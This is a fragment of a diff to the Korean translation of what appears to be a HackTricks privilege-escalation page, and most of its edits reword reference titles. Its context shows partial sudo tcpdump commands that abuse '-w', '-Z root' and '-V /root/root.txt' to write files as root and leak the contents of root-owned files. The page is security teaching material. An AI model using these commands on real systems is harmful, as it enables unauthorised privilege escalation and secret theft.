+<summary>정확한 ASCII 페이로드가 포함된 PCAP을 만들고 루트 권한으로 기록합니다</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -279,7 +279,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
 
 </details>
 
-- `-V <file>`을 사용한 임의 파일 읽기/secret leak (저장 파일 목록으로 해석함). 오류 진단 메시지는 종종 각 줄을 그대로 출력하여 내용을 leak합니다.<sup>[[3]](#references)[[18]](#references)</sup>
+- `-V <file>`로 임의 파일을 읽거나 비밀 정보를 유출합니다(저장 파일 목록을 해석). 오류 진단 메시지에 행이 표시되는 경우가 많아 내용이 유출됩니다.<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
@@ -293,21 +293,21 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 
 - [1] [GTFOBins - tcpdump](https://gtfobins.github.io/gtfobins/tcpdump/)
 - [2] [GTFOBins - zip](https://gtfobins.github.io/gtfobins/zip/)
-- [3] [0xdf - HTB Dump: Zip 인자 인젝션을 통한 RCE + tcpdump sudo 설정 오류 권한 상승](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
+- [3] [0xdf - HTB 덤프: Zip 인수 삽입을 통한 RCE + tcpdump sudo 설정 오류를 이용한 권한 상승](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
 - [4] [FiberGateway GR241AG - 전체 익스플로잇 체인](https://r0ny.net/FiberGateway-GR241AG-Full-Exploit-Chain/)
-- [5] [Elastic - 와일드카드 인젝션을 통한 잠재적 셸 탐지](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
-- [6] [미래로 돌아가다: 제멋대로 날뛰는 Unix 와일드카드 (DefenseCode)](https://www.exploit-db.com/papers/33930)
+- [5] [Elastic - 와일드카드 삽입을 통한 셸 실행 가능성 탐지됨](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
+- [6] [미래로 돌아가다: 유닉스 와일드카드의 폭주(DefenseCode)](https://www.exploit-db.com/papers/33930)
 - [7] [wildpwn](https://github.com/localh0t/wildpwn)
 - [8] [GNU Coreutils `chown` 호출](https://www.gnu.org/software/coreutils/manual/html_node/chown-invocation.html)
 - [9] [GNU Coreutils `chmod` 호출](https://www.gnu.org/software/coreutils/manual/html_node/chmod-invocation.html)
 - [10] [GNU tar 체크포인트](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
-- [11] [bsdtar(1) 설명서](https://man.freebsd.org/cgi/man.cgi?query=bsdtar&sektion=1)
-- [12] [rsync(1) 설명서](https://download.samba.org/pub/rsync/rsync.1)
+- [11] [bsdtar(1) 매뉴얼](https://man.freebsd.org/cgi/man.cgi?query=bsdtar&sektion=1)
+- [12] [rsync(1) 매뉴얼](https://download.samba.org/pub/rsync/rsync.1)
 - [13] [7-Zip 명령줄 구문](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
 - [14] [pspy](https://github.com/DominicBreuker/pspy)
-- [15] [flock(1) 설명서](https://kernel.googlesource.com/pub/scm/utils/util-linux/util-linux/+/refs/tags/v2.41.1/sys-utils/flock.1.adoc)
-- [16] [Git 설정 문서](https://git-scm.com/docs/git-config)
-- [17] [OpenBSD `scp` 설명서](https://man.openbsd.org/scp)
-- [18] [tcpdump(8) 설명서](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
+- [15] [flock(1) 매뉴얼](https://kernel.googlesource.com/pub/scm/utils/util-linux/util-linux/+/refs/tags/v2.41.1/sys-utils/flock.1.adoc)
+- [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
+- [17] [OpenBSD `scp` 매뉴얼](https://man.openbsd.org/scp)
+- [18] [tcpdump(8) 매뉴얼](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
 
 {{#include ../../banners/hacktricks-training.md}}
